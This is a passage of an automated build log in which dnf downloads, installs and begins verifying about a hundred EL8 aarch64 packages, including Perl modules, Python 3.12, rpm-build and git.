+2026-12-08T10:39:03.4373936Z (21/105): perl-Mozilla-CA-20160104-7.module+el8 201 kB/s |  14 kB     00:00    
+2026-12-08T10:39:03.4801117Z (22/105): perl-Net-SSLeay-1.88-2.module+el8.9.0 5.3 MB/s | 372 kB     00:00    
+2026-12-08T10:39:03.5058871Z (23/105): perl-TermReadKey-2.37-7.el8.aarch64.r 564 kB/s |  39 kB     00:00    
+2026-12-08T10:39:03.5168392Z (24/105): perl-libnet-3.11-3.el8.noarch.rpm     1.5 MB/s | 120 kB     00:00    
+2026-12-08T10:39:03.5475704Z (25/105): perl-srpm-macros-1-25.el8.noarch.rpm  144 kB/s | 9.7 kB     00:00    
+2026-12-08T10:39:03.5736993Z (26/105): python-rpm-macros-3-45.el8.noarch.rpm 220 kB/s |  15 kB     00:00    
+2026-12-08T10:39:03.5843339Z (27/105): python-srpm-macros-3-45.el8.noarch.rp 223 kB/s |  15 kB     00:00    
+2026-12-08T10:39:03.6146884Z (28/105): python3-rpm-macros-3-45.el8.noarch.rp 213 kB/s |  14 kB     00:00    
+2026-12-08T10:39:03.6419763Z (29/105): python3.12-3.12.16-2.el8_10.aarch64.r 473 kB/s |  32 kB     00:00    
+2026-12-08T10:39:03.7367848Z (30/105): python3.12-pip-23.2.1-4.el8.noarch.rp  26 MB/s | 3.2 MB     00:00    
+2026-12-08T10:39:03.7571165Z (31/105): python3.12-pip-wheel-23.2.1-4.el8.noa  13 MB/s | 1.5 MB     00:00    
+2026-12-08T10:39:03.8198863Z (32/105): python3.12-setuptools-68.2.2-5.el8_10  21 MB/s | 1.7 MB     00:00    
+2026-12-08T10:39:03.8256396Z (33/105): qt5-srpm-macros-5.15.3-1.el8_10.noarc 140 kB/s | 9.6 kB     00:00    
+2026-12-08T10:39:03.8883558Z (34/105): python3.12-libs-3.12.16-2.el8_10.aarc  32 MB/s | 9.8 MB     00:00    
+2026-12-08T10:39:03.8891305Z (35/105): redhat-rpm-config-131-1.el8.noarch.rp 1.3 MB/s |  90 kB     00:00    
+2026-12-08T10:39:03.8932084Z (36/105): rpm-build-4.14.3-34.el8_10.aarch64.rp 2.5 MB/s | 173 kB     00:00    
+2026-12-08T10:39:03.9400982Z (37/105): bzip2-1.0.6-28.el8_10.aarch64.rpm     1.2 MB/s |  59 kB     00:00    
+2026-12-08T10:39:03.9560434Z (38/105): rust-srpm-macros-5-2.el8.noarch.rpm   121 kB/s | 8.2 kB     00:00    
+2026-12-08T10:39:03.9574741Z (39/105): zstd-1.4.4-1.el8.aarch64.rpm          4.3 MB/s | 302 kB     00:00    
+2026-12-08T10:39:03.9761112Z (40/105): cpio-2.12-11.el8.aarch64.rpm          7.1 MB/s | 259 kB     00:00    
+2026-12-08T10:39:04.0011644Z (41/105): elfutils-debuginfod-client-0.190-2.el 2.9 MB/s |  75 kB     00:00    
+2026-12-08T10:39:04.0222534Z (42/105): emacs-filesystem-26.1-15.el8_10.5.noa 3.3 MB/s |  71 kB     00:00    
+2026-12-08T10:39:04.0249508Z (43/105): diffutils-3.6-6.el8.aarch64.rpm       5.0 MB/s | 351 kB     00:00    
+2026-12-08T10:39:04.0261854Z (44/105): elfutils-0.190-2.el8.aarch64.rpm      7.9 MB/s | 552 kB     00:00    
+2026-12-08T10:39:04.0459893Z (45/105): file-5.33-26.el8.aarch64.rpm          3.2 MB/s |  77 kB     00:00    
+2026-12-08T10:39:04.0549028Z (46/105): findutils-4.6.0-24.el8_10.aarch64.rpm  17 MB/s | 523 kB     00:00    
+2026-12-08T10:39:04.0705906Z (47/105): glibc-gconv-extra-2.28-251.el8_10.2.a  40 MB/s | 1.8 MB     00:00    
+2026-12-08T10:39:04.0794941Z (48/105): groff-base-1.22.3-18.el8.aarch64.rpm   29 MB/s | 989 kB     00:00    
+2026-12-08T10:39:04.0852429Z (49/105): libbabeltrace-1.5.4-4.el8.aarch64.rpm 6.1 MB/s | 188 kB     00:00    
+2026-12-08T10:39:04.0935109Z (50/105): libedit-3.1-23.20170329cvs.el8.aarch6 4.2 MB/s |  98 kB     00:00    
+2026-12-08T10:39:04.1026800Z (51/105): libpkgconf-1.4.2-1.el8.aarch64.rpm    1.4 MB/s |  33 kB     00:00    
+2026-12-08T10:39:04.1147391Z (52/105): libtool-ltdl-2.4.6-25.el8.aarch64.rpm 1.9 MB/s |  56 kB     00:00    
+2026-12-08T10:39:04.1185684Z (53/105): ncurses-6.1-10.20180224.el8.aarch64.r  15 MB/s | 382 kB     00:00    
+2026-12-08T10:39:04.1379080Z (54/105): openssh-8.0p1-35.el8_10.aarch64.rpm    14 MB/s | 494 kB     00:00    
+2026-12-08T10:39:04.1431343Z (55/105): openssh-clients-8.0p1-35.el8_10.aarch  22 MB/s | 633 kB     00:00    
+2026-12-08T10:39:04.1464299Z (56/105): openssl-1.1.1k-12.el8_9.aarch64.rpm    24 MB/s | 691 kB     00:00    
+2026-12-08T10:39:04.1605183Z (57/105): patch-2.7.6-12.el8_10.aarch64.rpm     5.8 MB/s | 133 kB     00:00    
+2026-12-08T10:39:04.1689204Z (58/105): perl-Carp-1.42-396.el8.noarch.rpm     1.1 MB/s |  29 kB     00:00    
+2026-12-08T10:39:04.1707631Z (59/105): perl-Data-Dumper-2.167-399.el8.aarch6 2.2 MB/s |  56 kB     00:00    
+2026-12-08T10:39:04.1905953Z (60/105): perl-Exporter-5.72-396.el8.noarch.rpm 1.6 MB/s |  33 kB     00:00    
+2026-12-08T10:39:04.1920104Z (61/105): perl-Errno-1.28-423.el8_10.1.aarch64. 3.2 MB/s |  76 kB     00:00    
+2026-12-08T10:39:04.1943664Z (62/105): perl-Encode-2.97-3.el8.aarch64.rpm     43 MB/s | 1.5 MB     00:00    
+2026-12-08T10:39:04.2160012Z (63/105): perl-File-Path-2.15-2.el8.noarch.rpm  1.4 MB/s |  37 kB     00:00    
+2026-12-08T10:39:04.2187191Z (64/105): perl-File-Temp-0.230.600-1.el8.noarch 2.3 MB/s |  62 kB     00:00    
+2026-12-08T10:39:04.2212285Z (65/105): perl-Getopt-Long-2.50-4.el8.noarch.rp 2.3 MB/s |  62 kB     00:00    
+2026-12-08T10:39:04.2368919Z (66/105): perl-HTTP-Tiny-0.074-3.el8.noarch.rpm 2.7 MB/s |  58 kB     00:00    
+2026-12-08T10:39:04.2438333Z (67/105): perl-IO-1.38-423.el8_10.1.aarch64.rpm 5.5 MB/s | 141 kB     00:00    
+2026-12-08T10:39:04.2447892Z (68/105): perl-MIME-Base64-3.15-396.el8.aarch64 1.2 MB/s |  30 kB     00:00    
+2026-12-08T10:39:04.2605778Z (69/105): perl-PathTools-3.74-1.el8.aarch64.rpm 3.7 MB/s |  89 kB     00:00    
+2026-12-08T10:39:04.2640086Z (70/105): perl-Pod-Perldoc-3.28-396.el8.noarch. 4.4 MB/s |  85 kB     00:00    
+2026-12-08T10:39:04.2657127Z (71/105): perl-Pod-Escapes-1.07-395.el8.noarch. 889 kB/s |  19 kB     00:00    
+2026-12-08T10:39:04.2830221Z (72/105): perl-Pod-Simple-3.35-395.el8.noarch.r 9.3 MB/s | 212 kB     00:00    
+2026-12-08T10:39:04.2836378Z (73/105): perl-Pod-Usage-1.69-395.el8.noarch.rp 1.7 MB/s |  33 kB     00:00    
+2026-12-08T10:39:04.2936036Z (74/105): perl-Scalar-List-Utils-1.49-2.el8.aar 2.3 MB/s |  65 kB     00:00    
+2026-12-08T10:39:04.3038353Z (75/105): perl-Socket-2.027-3.el8.aarch64.rpm   2.7 MB/s |  58 kB     00:00    
+2026-12-08T10:39:04.3045125Z (76/105): perl-Storable-3.11-3.el8.aarch64.rpm  4.4 MB/s |  94 kB     00:00    
+2026-12-08T10:39:04.3148939Z (77/105): perl-Term-ANSIColor-4.06-396.el8.noar 2.1 MB/s |  45 kB     00:00    
+2026-12-08T10:39:04.3283646Z (78/105): perl-Term-Cap-1.17-395.el8.noarch.rpm 887 kB/s |  22 kB     00:00    
+2026-12-08T10:39:04.3288050Z (79/105): perl-Text-ParseWords-3.30-395.el8.noa 696 kB/s |  17 kB     00:00    
+2026-12-08T10:39:04.3409648Z (80/105): perl-Text-Tabs+Wrap-2013.0523-395.el8 884 kB/s |  23 kB     00:00    
+2026-12-08T10:39:04.3533207Z (81/105): perl-URI-1.73-4.el8_10.noarch.rpm     4.6 MB/s | 116 kB     00:00    
+2026-12-08T10:39:04.3542302Z (82/105): perl-Time-Local-1.280-1.el8.noarch.rp 1.2 MB/s |  32 kB     00:00    
+2026-12-08T10:39:04.3748421Z (83/105): perl-constant-1.33-396.el8.noarch.rpm 1.1 MB/s |  24 kB     00:00    
+2026-12-08T10:39:04.3760052Z (84/105): perl-Unicode-Normalize-1.25-396.el8.a 2.2 MB/s |  77 kB     00:00    
+2026-12-08T10:39:04.4074987Z (85/105): perl-interpreter-5.26.3-423.el8_10.1. 119 MB/s | 6.3 MB     00:00    
+2026-12-08T10:39:04.4084430Z (86/105): perl-macros-5.26.3-423.el8_10.1.aarch 2.2 MB/s |  72 kB     00:00    
+2026-12-08T10:39:04.4165499Z (87/105): perl-libs-5.26.3-423.el8_10.1.aarch64  35 MB/s | 1.5 MB     00:00    
+2026-12-08T10:39:04.4323396Z (88/105): perl-parent-0.237-1.el8.noarch.rpm    768 kB/s |  19 kB     00:00    
+2026-12-08T10:39:04.4328064Z (89/105): perl-podlators-4.11-1.el8.noarch.rpm  4.7 MB/s | 117 kB     00:00    
+2026-12-08T10:39:04.4388941Z (90/105): perl-threads-2.21-2.el8.aarch64.rpm   2.6 MB/s |  59 kB     00:00    
+2026-12-08T10:39:04.4506033Z (91/105): pkgconf-1.4.2-1.el8.aarch64.rpm       2.0 MB/s |  36 kB     00:00    
+2026-12-08T10:39:04.4569848Z (92/105): perl-threads-shared-1.58-2.el8.aarch6 1.9 MB/s |  46 kB     00:00    
+2026-12-08T10:39:04.4578397Z (93/105): pkgconf-m4-1.4.2-1.el8.noarch.rpm     849 kB/s |  16 kB     00:00    
+2026-12-08T10:39:04.4757774Z (94/105): pkgconf-pkg-config-1.4.2-1.el8.aarch6 564 kB/s |  14 kB     00:00    
+2026-12-08T10:39:04.4770414Z (95/105): xz-5.2.4-4.el8_6.aarch64.rpm          7.7 MB/s | 152 kB     00:00    
+2026-12-08T10:39:04.4864215Z (96/105): unzip-6.0-48.el8_10.aarch64.rpm       6.3 MB/s | 189 kB     00:00    
+2026-12-08T10:39:04.4994369Z (97/105): zip-3.0-23.el8.aarch64.rpm             11 MB/s | 264 kB     00:00    
+2026-12-08T10:39:04.5078925Z (98/105): expat-2.5.0-10.el8_10.aarch64.rpm     5.7 MB/s | 125 kB     00:00    
+2026-12-08T10:39:04.5229209Z (99/105): gzip-1.9-15.el8_10.aarch64.rpm        6.8 MB/s | 164 kB     00:00    
+2026-12-08T10:39:04.5291693Z (100/105): python3-rpm-4.14.3-34.el8_10.aarch64 7.2 MB/s | 155 kB     00:00    
+2026-12-08T10:39:04.5491214Z (101/105): rpm-4.14.3-34.el8_10.aarch64.rpm      20 MB/s | 544 kB     00:00    
+2026-12-08T10:39:04.5500995Z (102/105): rpm-build-libs-4.14.3-34.el8_10.aarc 7.1 MB/s | 151 kB     00:00    
+2026-12-08T10:39:04.5730580Z (103/105): rpm-libs-4.14.3-34.el8_10.aarch64.rp  14 MB/s | 330 kB     00:00    
+2026-12-08T10:39:04.5762378Z (104/105): tar-1.30-13.el8_10.aarch64.rpm        31 MB/s | 835 kB     00:00    
+2026-12-08T10:39:04.8239317Z (105/105): dpkg-1.20.9-4.el8.aarch64.rpm        4.2 MB/s | 1.5 MB     00:00    
+2026-12-08T10:39:04.8258431Z --------------------------------------------------------------------------------
+2026-12-08T10:39:04.8260771Z Total                                            21 MB/s |  62 MB     00:02     
+2026-12-08T10:39:05.6358607Z Extra Packages for Enterprise Linux 8 - aarch64 1.6 MB/s | 1.6 kB     00:00    
+2026-12-08T10:39:05.7002680Z Importing GPG key 0x2F86D6A1:
+2026-12-08T10:39:05.7003155Z  Userid     : "Fedora EPEL (8) <epel@fedoraproject.org>"
+2026-12-08T10:39:05.7003537Z  Fingerprint: 94E2 79EB 8D8F 25B2 1810 ADF1 21EA 45AB 2F86 D6A1
+2026-12-08T10:39:05.7003879Z  From       : /etc/pki/rpm-gpg/RPM-GPG-KEY-EPEL-8
+2026-12-08T10:39:05.7025928Z Key imported successfully
+2026-12-08T10:39:05.7673651Z Running transaction check
+2026-12-08T10:39:05.8104060Z Transaction check succeeded.
+2026-12-08T10:39:05.8104498Z Running transaction test
+2026-12-08T10:39:06.0599124Z Transaction test succeeded.
+2026-12-08T10:39:06.0611852Z Running transaction
+2026-12-08T10:39:06.3906420Z   Preparing        :                                                        1/1 
+2026-12-08T10:39:06.3930676Z   Upgrading        : rpm-libs-4.14.3-34.el8_10.aarch64                    1/112 
+2026-12-08T10:39:06.4363027Z   Running scriptlet: rpm-libs-4.14.3-34.el8_10.aarch64                    1/112 
+2026-12-08T10:39:06.4467728Z   Upgrading        : rpm-4.14.3-34.el8_10.aarch64                         2/112 
+2026-12-08T10:39:06.4496476Z   Upgrading        : expat-2.5.0-10.el8_10.aarch64                        3/112 
+2026-12-08T10:39:06.4556033Z   Installing       : python-srpm-macros-3-45.el8.noarch                   4/112 
+2026-12-08T10:39:06.4579155Z   Upgrading        : rpm-build-libs-4.14.3-34.el8_10.aarch64              5/112 
+2026-12-08T10:39:06.4974862Z   Running scriptlet: rpm-build-libs-4.14.3-34.el8_10.aarch64              5/112 
+2026-12-08T10:39:06.5000771Z   Upgrading        : tar-2:1.30-13.el8_10.aarch64                         6/112 
+2026-12-08T10:39:06.5159834Z   Running scriptlet: tar-2:1.30-13.el8_10.aarch64                         6/112 
+2026-12-08T10:39:06.5408145Z   Installing       : unzip-6.0-48.el8_10.aarch64                          7/112 
+2026-12-08T10:39:06.5433754Z   Installing       : findutils-1:4.6.0-24.el8_10.aarch64                  8/112 
+2026-12-08T10:39:06.5523501Z   Running scriptlet: findutils-1:4.6.0-24.el8_10.aarch64                  8/112 
+2026-12-08T10:39:06.5685804Z   Installing       : file-5.33-26.el8.aarch64                             9/112 
+2026-12-08T10:39:06.5714092Z   Installing       : zip-3.0-23.el8.aarch64                              10/112 
+2026-12-08T10:39:06.5733060Z   Installing       : python-rpm-macros-3-45.el8.noarch                   11/112 
+2026-12-08T10:39:06.5759387Z   Installing       : python3-rpm-macros-3-45.el8.noarch                  12/112 
+2026-12-08T10:39:06.5857672Z   Installing       : efi-srpm-macros-3-3.el8.noarch                      13/112 
+2026-12-08T10:39:06.5880752Z   Upgrading        : gzip-1.9-15.el8_10.aarch64                          14/112 
+2026-12-08T10:39:06.6034857Z   Running scriptlet: gzip-1.9-15.el8_10.aarch64                          14/112 
+2026-12-08T10:39:06.6067685Z   Installing       : xz-5.2.4-4.el8_6.aarch64                            15/112 
+2026-12-08T10:39:06.6142366Z   Installing       : pkgconf-m4-1.4.2-1.el8.noarch                       16/112 
+2026-12-08T10:39:06.6492793Z   Installing       : patch-2.7.6-12.el8_10.aarch64                       17/112 
+2026-12-08T10:39:06.6526465Z   Installing       : openssl-1:1.1.1k-12.el8_9.aarch64                   18/112 
+2026-12-08T10:39:06.6880867Z   Running scriptlet: openssh-8.0p1-35.el8_10.aarch64                     19/112 
+2026-12-08T10:39:06.7050054Z   Installing       : openssh-8.0p1-35.el8_10.aarch64                     19/112 
+2026-12-08T10:39:06.7093270Z   Installing       : ncurses-6.1-10.20180224.el8.aarch64                 20/112 
+2026-12-08T10:39:06.7113829Z   Installing       : libtool-ltdl-2.4.6-25.el8.aarch64                   21/112 
+2026-12-08T10:39:06.7203325Z   Running scriptlet: libtool-ltdl-2.4.6-25.el8.aarch64                   21/112 
+2026-12-08T10:39:06.7244766Z   Installing       : libpkgconf-1.4.2-1.el8.aarch64                      22/112 
+2026-12-08T10:39:06.7273639Z   Installing       : pkgconf-1.4.2-1.el8.aarch64                         23/112 
+2026-12-08T10:39:06.7342266Z   Installing       : pkgconf-pkg-config-1.4.2-1.el8.aarch64              24/112 
+2026-12-08T10:39:06.7680998Z   Installing       : libedit-3.1-23.20170329cvs.el8.aarch64              25/112 
+2026-12-08T10:39:07.2631567Z   Installing       : openssh-clients-8.0p1-35.el8_10.aarch64             26/112 
+2026-12-08T10:39:07.4653945Z   Installing       : git-core-2.43.7-2.el8_10.aarch64                    27/112 
+2026-12-08T10:39:07.4815633Z   Installing       : git-core-doc-2.43.7-2.el8_10.noarch                 28/112 
+2026-12-08T10:39:07.4837001Z   Installing       : libbabeltrace-1.5.4-4.el8.aarch64                   29/112 
+2026-12-08T10:39:07.5508151Z   Running scriptlet: libbabeltrace-1.5.4-4.el8.aarch64                   29/112 
+2026-12-08T10:39:07.5557117Z   Installing       : groff-base-1.22.3-18.el8.aarch64                    30/112 
+2026-12-08T10:39:07.5596422Z   Installing       : perl-Digest-1.17-395.el8.noarch                     31/112 
+2026-12-08T10:39:07.5646217Z   Installing       : perl-Digest-MD5-2.55-396.el8.aarch64                32/112 
+2026-12-08T10:39:07.5729245Z   Installing       : perl-Data-Dumper-2.167-399.el8.aarch64              33/112 
+2026-12-08T10:39:07.5822463Z   Installing       : perl-libnet-3.11-3.el8.noarch                       34/112 
+2026-12-08T10:39:07.5853487Z   Installing       : perl-URI-1.73-4.el8_10.noarch                       35/112 
+2026-12-08T10:39:07.6059613Z   Installing       : perl-Pod-Escapes-1:1.07-395.el8.noarch              36/112 
+2026-12-08T10:39:07.6091606Z   Installing       : perl-Net-SSLeay-1.88-2.module+el8.9.0+1517+e71a7    37/112 
+2026-12-08T10:39:07.6131187Z   Installing       : perl-Mozilla-CA-20160104-7.module+el8.9.0+1521+0    38/112 
+2026-12-08T10:39:07.6164314Z   Installing       : perl-IO-Socket-IP-0.39-5.el8.noarch                 39/112 
+2026-12-08T10:39:07.6302235Z   Installing       : perl-Time-Local-1:1.280-1.el8.noarch                40/112 
+2026-12-08T10:39:07.6346160Z   Installing       : perl-IO-Socket-SSL-2.066-4.module+el8.9.0+1517+e    41/112 
+2026-12-08T10:39:07.6376134Z   Installing       : perl-Term-ANSIColor-4.06-396.el8.noarch             42/112 
+2026-12-08T10:39:07.6424130Z   Installing       : perl-Term-Cap-1.17-395.el8.noarch                   43/112 
+2026-12-08T10:39:07.6551774Z   Installing       : perl-File-Temp-0.230.600-1.el8.noarch               44/112 
+2026-12-08T10:39:07.6601777Z   Installing       : perl-Pod-Simple-1:3.35-395.el8.noarch               45/112 
+2026-12-08T10:39:07.6683057Z   Installing       : perl-HTTP-Tiny-0.074-3.el8.noarch                   46/112 
+2026-12-08T10:39:07.6750244Z   Installing       : perl-podlators-4.11-1.el8.noarch                    47/112 
+2026-12-08T10:39:07.6778416Z   Installing       : perl-Pod-Perldoc-3.28-396.el8.noarch                48/112 
+2026-12-08T10:39:07.6810114Z   Installing       : perl-Text-ParseWords-3.30-395.el8.noarch            49/112 
+2026-12-08T10:39:07.6846705Z   Installing       : perl-Pod-Usage-4:1.69-395.el8.noarch                50/112 
+2026-12-08T10:39:07.6914931Z   Installing       : perl-MIME-Base64-3.15-396.el8.aarch64               51/112 
+2026-12-08T10:39:07.6962731Z   Installing       : perl-Storable-1:3.11-3.el8.aarch64                  52/112 
+2026-12-08T10:39:07.6985501Z   Installing       : perl-Getopt-Long-1:2.50-4.el8.noarch                53/112 
+2026-12-08T10:39:07.7032641Z   Installing       : perl-Errno-1.28-423.el8_10.1.aarch64                54/112 
+2026-12-08T10:39:07.8047042Z   Installing       : perl-Socket-4:2.027-3.el8.aarch64                   55/112 
+2026-12-08T10:39:07.8089116Z   Installing       : perl-Encode-4:2.97-3.el8.aarch64                    56/112 
+2026-12-08T10:39:07.8119707Z   Installing       : perl-Carp-1.42-396.el8.noarch                       57/112 
+2026-12-08T10:39:07.9068186Z   Installing       : perl-Exporter-5.72-396.el8.noarch                   58/112 
+2026-12-08T10:39:07.9149362Z   Installing       : perl-libs-4:5.26.3-423.el8_10.1.aarch64             59/112 
+2026-12-08T10:39:07.9177041Z   Installing       : perl-Scalar-List-Utils-3:1.49-2.el8.aarch64         60/112 
+2026-12-08T10:39:07.9198060Z   Installing       : perl-parent-1:0.237-1.el8.noarch                    61/112 
+2026-12-08T10:39:07.9224754Z   Installing       : perl-macros-4:5.26.3-423.el8_10.1.aarch64           62/112 
+2026-12-08T10:39:07.9306339Z   Installing       : perl-Text-Tabs+Wrap-2013.0523-395.el8.noarch        63/112 
+2026-12-08T10:39:07.9343173Z   Installing       : perl-Unicode-Normalize-1.25-396.el8.aarch64         64/112 
+2026-12-08T10:39:07.9407701Z   Installing       : perl-File-Path-2.15-2.el8.noarch                    65/112 
+2026-12-08T10:39:07.9477714Z   Installing       : perl-IO-1.38-423.el8_10.1.aarch64                   66/112 
+2026-12-08T10:39:07.9510781Z   Installing       : perl-PathTools-3.74-1.el8.aarch64                   67/112 
+2026-12-08T10:39:07.9558128Z   Installing       : perl-constant-1.33-396.el8.noarch                   68/112 
+2026-12-08T10:39:07.9600875Z   Installing       : perl-threads-1:2.21-2.el8.aarch64                   69/112 
+2026-12-08T10:39:08.2269093Z   Installing       : perl-threads-shared-1.58-2.el8.aarch64              70/112 
+2026-12-08T10:39:08.2362455Z   Installing       : perl-interpreter-4:5.26.3-423.el8_10.1.aarch64      71/112 
+2026-12-08T10:39:08.2404888Z   Installing       : perl-Error-1:0.17025-2.el8.noarch                   72/112 
+2026-12-08T10:39:08.3982698Z   Installing       : perl-TermReadKey-2.37-7.el8.aarch64                 73/112 
+2026-12-08T10:39:08.4028347Z   Installing       : glibc-gconv-extra-2.28-251.el8_10.2.aarch64         74/112 
+2026-12-08T10:39:08.4110892Z   Running scriptlet: glibc-gconv-extra-2.28-251.el8_10.2.aarch64         74/112 
+2026-12-08T10:39:08.4150063Z   Installing       : emacs-filesystem-1:26.1-15.el8_10.5.noarch          75/112 
+2026-12-08T10:39:08.4195253Z   Installing       : perl-Git-2.43.7-2.el8_10.noarch                     76/112 
+2026-12-08T10:39:08.4236983Z   Installing       : git-2.43.7-2.el8_10.aarch64                         77/112 
+2026-12-08T10:39:08.4595695Z   Installing       : elfutils-debuginfod-client-0.190-2.el8.aarch64      78/112 
+2026-12-08T10:39:08.4798761Z   Installing       : elfutils-0.190-2.el8.aarch64                        79/112 
+2026-12-08T10:39:08.4817437Z   Installing       : diffutils-3.6-6.el8.aarch64                         80/112 
+2026-12-08T10:39:08.5023283Z   Running scriptlet: diffutils-3.6-6.el8.aarch64                         80/112 
+2026-12-08T10:39:08.5081012Z   Installing       : cpio-2.12-11.el8.aarch64                            81/112 
+2026-12-08T10:39:08.5245063Z   Installing       : bzip2-1.0.6-28.el8_10.aarch64                       82/112 
+2026-12-08T10:39:08.5268422Z   Installing       : zstd-1.4.4-1.el8.aarch64                            83/112 
+2026-12-08T10:39:08.5283436Z   Installing       : rust-srpm-macros-5-2.el8.noarch                     84/112 
+2026-12-08T10:39:08.5788360Z   Installing       : qt5-srpm-macros-5.15.3-1.el8_10.noarch              85/112 
+2026-12-08T10:39:08.5814040Z   Installing       : python3.12-pip-wheel-23.2.1-4.el8.noarch            86/112 
+2026-12-08T10:39:08.5831643Z   Installing       : perl-srpm-macros-1-25.el8.noarch                    87/112 
+2026-12-08T10:39:08.5848139Z   Installing       : openblas-srpm-macros-2-2.el8.noarch                 88/112 
+2026-12-08T10:39:08.5912768Z   Installing       : ocaml-srpm-macros-5-4.el8.noarch                    89/112 
+2026-12-08T10:39:08.5948769Z   Installing       : mpdecimal-2.5.1-3.el8.aarch64                       90/112 
+2026-12-08T10:39:08.5966456Z   Installing       : python3.12-3.12.16-2.el8_10.aarch64                 91/112 
+2026-12-08T10:39:09.1930972Z   Running scriptlet: python3.12-3.12.16-2.el8_10.aarch64                 91/112 
+2026-12-08T10:39:09.3112834Z   Installing       : python3.12-libs-3.12.16-2.el8_10.aarch64            92/112 
+2026-12-08T10:39:09.3189488Z   Installing       : python3.12-setuptools-68.2.2-5.el8_10.noarch        93/112 
+2026-12-08T10:39:09.3263278Z   Installing       : libatomic_ops-7.6.2-3.el8.aarch64                   94/112 
+2026-12-08T10:39:09.4913832Z   Installing       : gc-7.6.4-3.el8.aarch64                              95/112 
+2026-12-08T10:39:09.4960330Z   Installing       : guile-5:2.0.14-7.el8.aarch64                        96/112 
+2026-12-08T10:39:09.6486995Z   Running scriptlet: guile-5:2.0.14-7.el8.aarch64                        96/112 
+2026-12-08T10:39:09.6524222Z   Installing       : gdb-headless-8.2-20.1.el8_10.aarch64                97/112 
+2026-12-08T10:39:09.6540294Z   Installing       : go-srpm-macros-2-17.el8.noarch                      98/112 
+2026-12-08T10:39:09.6607071Z   Installing       : ghc-srpm-macros-1.4.2-7.el8.noarch                  99/112 
+2026-12-08T10:39:09.6661496Z   Installing       : dwz-0.12-10.el8.aarch64                            100/112 
+2026-12-08T10:39:09.6769328Z   Installing       : redhat-rpm-config-131-1.el8.noarch                 101/112 
+2026-12-08T10:39:09.8952613Z   Installing       : rpm-build-4.14.3-34.el8_10.aarch64                 102/112 
+2026-12-08T10:39:09.9031143Z   Installing       : python3.12-pip-23.2.1-4.el8.noarch                 103/112 
+2026-12-08T10:39:09.9896627Z   Running scriptlet: python3.12-pip-23.2.1-4.el8.noarch                 103/112 
+2026-12-08T10:39:10.0006994Z   Installing       : dpkg-1.20.9-4.el8.aarch64                          104/112 
+2026-12-08T10:39:10.0039350Z   Upgrading        : python3-rpm-4.14.3-34.el8_10.aarch64               105/112 
+2026-12-08T10:39:10.0068690Z   Cleanup          : python3-rpm-4.14.3-31.el8.aarch64                  106/112 
+2026-12-08T10:39:10.0069120Z   Cleanup          : rpm-build-libs-4.14.3-31.el8.aarch64               107/112 
+2026-12-08T10:39:10.0171616Z   Running scriptlet: rpm-build-libs-4.14.3-31.el8.aarch64               107/112 
+2026-12-08T10:39:10.0211914Z   Cleanup          : rpm-4.14.3-31.el8.aarch64                          108/112 
+2026-12-08T10:39:10.0212776Z   Cleanup          : rpm-libs-4.14.3-31.el8.aarch64                     109/112 
+2026-12-08T10:39:10.0305941Z   Running scriptlet: rpm-libs-4.14.3-31.el8.aarch64                     109/112 
+2026-12-08T10:39:10.0356831Z   Running scriptlet: tar-2:1.30-9.el8.aarch64                           110/112 
+2026-12-08T10:39:10.0384959Z   Cleanup          : tar-2:1.30-9.el8.aarch64                           110/112 
+2026-12-08T10:39:10.0434791Z   Running scriptlet: gzip-1.9-13.el8_5.aarch64                          111/112 
+2026-12-08T10:39:10.0464550Z   Cleanup          : gzip-1.9-13.el8_5.aarch64                          111/112 
+2026-12-08T10:39:10.0485350Z   Cleanup          : expat-2.2.5-13.el8_10.aarch64                      112/112 
+2026-12-08T10:39:10.0553583Z   Running scriptlet: guile-5:2.0.14-7.el8.aarch64                       112/112 
+2026-12-08T10:39:10.1262224Z   Running scriptlet: expat-2.2.5-13.el8_10.aarch64                      112/112 
+2026-12-08T10:39:10.1269984Z   Verifying        : dwz-0.12-10.el8.aarch64                              1/112 
+2026-12-08T10:39:10.1270401Z   Verifying        : efi-srpm-macros-3-3.el8.noarch                       2/112 
+2026-12-08T10:39:10.1270801Z   Verifying        : gc-7.6.4-3.el8.aarch64                               3/112 
+2026-12-08T10:39:10.1271166Z   Verifying        : gdb-headless-8.2-20.1.el8_10.aarch64                 4/112 
+2026-12-08T10:39:10.1271564Z   Verifying        : ghc-srpm-macros-1.4.2-7.el8.noarch                   5/112 
+2026-12-08T10:39:10.1271936Z   Verifying        : git-2.43.7-2.el8_10.aarch64                          6/112 
+2026-12-08T10:39:10.1272270Z   Verifying        : git-core-2.43.7-2.el8_10.aarch64                     7/112 
+2026-12-08T10:39:10.1272637Z   Verifying        : git-core-doc-2.43.7-2.el8_10.noarch                  8/112 
+2026-12-08T10:39:10.1272999Z   Verifying        : go-srpm-macros-2-17.el8.noarch                       9/112 
+2026-12-08T10:39:10.1273339Z   Verifying        : guile-5:2.0.14-7.el8.aarch64                        10/112 
+2026-12-08T10:39:10.1273736Z   Verifying        : libatomic_ops-7.6.2-3.el8.aarch64                   11/112 
+2026-12-08T10:39:10.1274126Z   Verifying        : mpdecimal-2.5.1-3.el8.aarch64                       12/112 
+2026-12-08T10:39:10.1274516Z   Verifying        : ocaml-srpm-macros-5-4.el8.noarch                    13/112 
+2026-12-08T10:39:10.1274882Z   Verifying        : openblas-srpm-macros-2-2.el8.noarch                 14/112 
+2026-12-08T10:39:10.1275237Z   Verifying        : perl-Digest-1.17-395.el8.noarch                     15/112 
+2026-12-08T10:39:10.1275645Z   Verifying        : perl-Digest-MD5-2.55-396.el8.aarch64                16/112 
+2026-12-08T10:39:10.1276002Z   Verifying        : perl-Error-1:0.17025-2.el8.noarch                   17/112 
+2026-12-08T10:39:10.1276585Z   Verifying        : perl-Git-2.43.7-2.el8_10.noarch                     18/112 
+2026-12-08T10:39:10.1276963Z   Verifying        : perl-IO-Socket-IP-0.39-5.el8.noarch                 19/112 
+2026-12-08T10:39:10.1277330Z   Verifying        : perl-IO-Socket-SSL-2.066-4.module+el8.9.0+1517+e    20/112 
+2026-12-08T10:39:10.1277757Z   Verifying        : perl-Mozilla-CA-20160104-7.module+el8.9.0+1521+0    21/112 
+2026-12-08T10:39:10.1278136Z   Verifying        : perl-Net-SSLeay-1.88-2.module+el8.9.0+1517+e71a7    22/112 
+2026-12-08T10:39:10.1278521Z   Verifying        : perl-TermReadKey-2.37-7.el8.aarch64                 23/112 
+2026-12-08T10:39:10.1278926Z   Verifying        : perl-libnet-3.11-3.el8.noarch                       24/112 
+2026-12-08T10:39:10.1279290Z   Verifying        : perl-srpm-macros-1-25.el8.noarch                    25/112 
+2026-12-08T10:39:10.1279717Z   Verifying        : python-rpm-macros-3-45.el8.noarch                   26/112 
